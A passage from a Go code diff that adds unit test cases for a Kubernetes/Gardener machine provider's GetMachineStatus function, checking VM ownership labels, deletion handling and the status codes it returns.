+				ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: spec.Project, Labels: labelsWithUID(ownerUID)},
+				Status:     vmv1.VirtualMachineStatus{State: vmv1.VirtualMachineStateRunning},
+			}},
+			machine:  unboundMachine(),
+			wantCode: codes.NotFound,
+		},
+		{
+			name: "unbound Machine gets NotFound even when a foreign VM exists",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: spec.Project, Labels: labelsWithUID(foreignUID)},
+				Status:     vmv1.VirtualMachineStatus{State: vmv1.VirtualMachineStateRunning},
+			}},
+			machine:  unboundMachine(),
+			wantCode: codes.NotFound,
+		},
+		{
+			name:     "bound Machine gets NotFound when its VM does not exist",
+			machine:  boundMachine(),
+			wantCode: codes.NotFound,
+		},
+		{
+			name: "returns status for bound Machine with owned VM",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: spec.Project, Labels: labelsWithUID(ownerUID)},
+				Status:     vmv1.VirtualMachineStatus{State: vmv1.VirtualMachineStateRunning},
+			}},
+			machine: boundMachine(),
+			want:    statusOK,
+		},
+		{
+			name: "recognizes VM without ownership label when Machine already has ProviderID",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: spec.Project, Labels: maps.Clone(spec.Labels)},
+				Status:     vmv1.VirtualMachineStatus{State: vmv1.VirtualMachineStateRunning},
+			}},
+			machine: boundMachine(),
+			want:    statusOK,
+		},
+		{
+			// Gardener re-creates Machine objects with new UIDs when a shoot's control plane is migrated.
+			name: "recognizes VM with stale ownership label for bound Machine after control-plane migration",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: spec.Project, Labels: labelsWithUID("uid-before-migration")},
+				Status:     vmv1.VirtualMachineStatus{State: vmv1.VirtualMachineStateRunning},
+			}},
+			machine: boundMachine(),
+			want:    statusOK,
+		},
+		{
+			name: "recognizes VM without ownership label during deletion when spec.Labels match",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: spec.Project, Labels: maps.Clone(spec.Labels)},
+			}},
+			machine: deletingMachine(),
+			want:    statusOK,
+		},
+		{
+			name: "returns NotFound for foreign VM during deletion so MCM does not wedge",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: spec.Project, Labels: map[string]string{machineUIDLabel: string(foreignUID)}},
+			}},
+			machine:  deletingMachine(),
+			wantCode: codes.NotFound,
+		},
+		{
+			name: "returns Aborted when bound Machine's VM is terminating",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:              machineName,
+					Namespace:         spec.Project,
+					DeletionTimestamp: &now,
+					Finalizers:        []string{"test/hold"},
+					Labels:            labelsWithUID(ownerUID),
+				},
+			}},
+			machine:  boundMachine(),
+			wantCode: codes.Aborted,
+		},
+		{
+			name: "returns ResourceExhausted when bound Machine's VM is Unschedulable",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: spec.Project, Labels: labelsWithUID(ownerUID)},
+				Status: vmv1.VirtualMachineStatus{
+					State:   vmv1.VirtualMachineStateUnschedulable,
+					Reason:  "InsufficientCPU",
+					Message: "not enough CPU",
+				},
+			}},
+			machine:  boundMachine(),
+			wantCode: codes.ResourceExhausted,
+		},
+		{
+			name: "returns status for Unschedulable owned VM during deletion",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: spec.Project, Labels: labelsWithUID(ownerUID)},
+				Status:     vmv1.VirtualMachineStatus{State: vmv1.VirtualMachineStateUnschedulable},
+			}},
+			machine: deletingMachine(),
+			want:    statusOK,
+		},
+		{
+			name:     "returns InvalidArgument on malformed MachineClass",
+			machine:  unboundMachine(),
+			rawSpec:  []byte(`{invalid-json`),
+			wantCode: codes.InvalidArgument,
+		},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(tt.initObjs...).Build()
+			p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+			raw := mustMarshalSpec(t, spec)
+			if tt.rawSpec != nil {
+				raw = runtime.RawExtension{Raw: tt.rawSpec}
+			}
+
+			got, err := p.GetMachineStatus(context.Background(), &driver.GetMachineStatusRequest{
+				Machine:      tt.machine,
+				MachineClass: &v1alpha1.MachineClass{ProviderSpec: raw},
+				Secret:       &corev1.Secret{},
+			})
+			if tt.wantCode != 0 {
+				assertStatusCode(t, err, tt.wantCode)
+				return
+			}
+			if err != nil {
+				t.Fatalf("GetMachineStatus() unexpected error = %v", err)
+			}
+			if !reflect.DeepEqual(got, tt.want) {
+				t.Errorf("GetMachineStatus() = %+v, want %+v", got, tt.want)
 			}
 		})
 	}
